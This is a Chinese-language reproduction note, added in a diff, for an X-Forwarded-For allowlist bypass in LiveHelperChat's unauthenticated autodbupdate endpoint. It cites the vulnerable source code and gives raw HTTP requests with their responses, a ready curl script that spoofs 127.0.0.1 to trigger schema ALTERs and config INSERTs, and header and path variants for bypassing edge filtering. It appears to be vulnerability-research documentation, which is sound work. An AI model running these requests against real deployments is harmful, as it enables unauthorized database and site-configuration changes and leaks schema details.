@@ -1,0 +1,122 @@
+# LiveHelperChat autodbupdate XFF 白名单绕过 —— 复现笔记
+
+## 1. 定位与指纹
+
+LiveHelperChat（LHC）路由形如 `/index.php/<module>/<action>`。DB 自动更新端点是：
+
+    /index.php/system/autodbupdate      → modules/lhsystem/autodbupdate.php
+
+源码要点（静态证据，用于归因，不要作为已利用证据）：
+
+- `modules/lhsystem/autodbupdate.php`：**没有 validateRequest / 没有登录校验**，进入即取配置里的 `update_ip` 与当前客户端 IP 比对，命中就调 `erLhcoreClassUpdate::doTablesUpdate()`。
+- `lib/core/lhcore/lhipdetect.php` `erLhcoreClassIPDetect::getIP()`：
+  ```php
+  if (isset($_SERVER['HTTP_X_FORWARDED_FOR']) && $_SERVER['HTTP_X_FORWARDED_FOR'] != '')
+      $IP = trim(current(explode(',', $_SERVER['HTTP_X_FORWARDED_FOR'])));
+  else
+      $IP = $_SERVER['REMOTE_ADDR'];
+  ```
+  → 只要请求带 XFF，**首值**直接覆盖真实来源，且不校验请求是否来自可信代理。
+- `modules/lhinstall/install.php`（约 1386 行）：安装时写入默认 `update_ip = '127.0.0.1'`。
+
+三者叠加 = 匿名攻击者用 `X-Forwarded-For: 127.0.0.1` 即可冒充「本机运维」。
+
+## 2. 放行后服务端做了什么
+
+`erLhcoreClassUpdate::doTablesUpdate()`：
+
+1. 拉取上游 `structure.json`（GitHub master，超时约 5s）；
+2. 对每个表执行 `SHOW FULL COLUMNS` / `SHOW INDEX`（**读**：可据此推断全库表结构）；
+3. 差异存在时 `ALTER TABLE`（**写**：改生产表结构）；
+4. `INSERT INTO lh_chat_config`（**写**：改站点配置）。
+
+即：一次匿名 GET = 一次无人值守的「库结构升级 + 站点配置覆盖」，并把 MySQL 原生错误回显给未认证者。
+
+## 3. 四步对照请求（原始报文）
+
+### ① 基线（无伪装）
+```
+GET /index.php/system/autodbupdate HTTP/1.1
+Host: <LHC_HOST>
+User-Agent: <BROWSER_UA>
+```
+→ `HTTP/2 200`，`content-length: 42`
+```
+Your IP is not allowed to perform updates
+```
+
+### ② 闸门读 XFF，且 8.8.8.8 不在白名单
+```
+GET /index.php/system/autodbupdate HTTP/1.1
+Host: <LHC_HOST>
+X-Forwarded-For: 8.8.8.8
+User-Agent: <BROWSER_UA>
+```
+→ `HTTP/2 200`，`content-length: 42`，同上（拒绝）
+
+### ③ 取首值而非末值（排除「链尾值命中」的解释）
+```
+GET /index.php/system/autodbupdate HTTP/1.1
+Host: <LHC_HOST>
+X-Forwarded-For: 8.8.8.8,127.0.0.1
+User-Agent: <BROWSER_UA>
+```
+→ `HTTP/2 200`，`content-length: 42`，同上（仍拒绝，因为首值是 8.8.8.8）
+
+### ④ 伪造 127.0.0.1，通过白名单
+```
+GET /index.php/system/autodbupdate HTTP/1.1
+Host: <LHC_HOST>
+X-Forwarded-For: 127.0.0.1
+User-Agent: <BROWSER_UA>
+```
+→ `HTTP/2 200`，`content-length: 102`
+```
+ERROR:
+SQLSTATE[22001]: String data, right truncated: 1406 Data too long for column 'explain' at row 1
+```
+
+**判读**：42B → 102B 且 body 变成 MySQL 原生错误，说明 ④ 已穿过 IP 闸门、走到了 DB 写入阶段（只是 INSERT 被列长度拒绝）。`cf-cache-status: DYNAMIC` 排除「命中缓存」这一解释。
+
+## 4. 等价 curl 脚本
+
+```bash
+H='https://<LHC_HOST>'
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36'
+P='/index.php/system/autodbupdate'
+
+echo '--- 1 baseline'
+curl -sS -D - --max-time 90 -A "$UA" "$H$P" | head -20
+
+echo '--- 2 xff 8.8.8.8'
+curl -sS -D - --max-time 90 -A "$UA" -H 'X-Forwarded-For: 8.8.8.8' "$H$P" | head -20
+
+echo '--- 3 xff first-value'
+curl -sS -D - --max-time 90 -A "$UA" -H 'X-Forwarded-For: 8.8.8.8,127.0.0.1' "$H$P" | head -20
+
+echo '--- 4 xff loopback => bypass'
+curl -sS -D - --max-time 90 -A "$UA" -H 'X-Forwarded-For: 127.0.0.1' "$H$P" | head -20
+```
+
+## 5. 变体与兜底
+
+| 变体 | 说明 |
+|---|---|
+| `X-Forwarded-For: 127.0.0.1, 8.8.8.8` | 若仍放行，说明白名单判定走的是「任一值命中」而非首值，结论要改成「多值注入」 |
+| `X-Forwarded-For: ::1` | 白名单若配了 IPv6 回环 |
+| `X-Real-IP` / `Client-IP` / `Forwarded: for=127.0.0.1` | 该实例只读 XFF，其他头无效；换 LHC 分支/改过的实例时值得一试 |
+| 无头直接访问 | 若直接放行 → 不是本条根因（update_ip 被清空），单独立项 |
+| `/index.php/system/autodbupdate/`（尾斜杠）、`/index.php/System/AutoDbUpdate` | 绕过前置 nib 前缀精确匹配 |
+
+## 6. 真伪判据（写报告时的措辞边界）
+
+成立：④ 的响应与 ①②③ 基线不同构，且能证明触达后端逻辑（本例为 MySQL SQLSTATE 回显）。
+不成立：④ 与基线逐字节同构（42B 拒绝）→ 边缘层或白名单未命中，**不许**把 200 状态码本身当绕过证据。
+不要夸大：「已到达 MySQL 写语句并被列长度拒绝」≠「已成功写入」≠「可任意 SQL」。如果要证明写入成功，需找到一条不被列长度约束的 INSERT 路径，或从站点配置变更的可观测效果（例如后台配置项值变化）反证。
+
+## 7. 影响定性
+
+- 非预期数据库写（结构 + 站点配置）—— 完整性风险；
+- 数据库错误/表结构信息泄露 —— 读面；
+- 3.26 的 PHP 代码与升级后的库结构可能不匹配 → 站点可用性风险；
+- 与 `lib/vendor/composer/installed.json` 匿名可读（同族 LHC 条目）叠加，可精确定位受影响版本面。
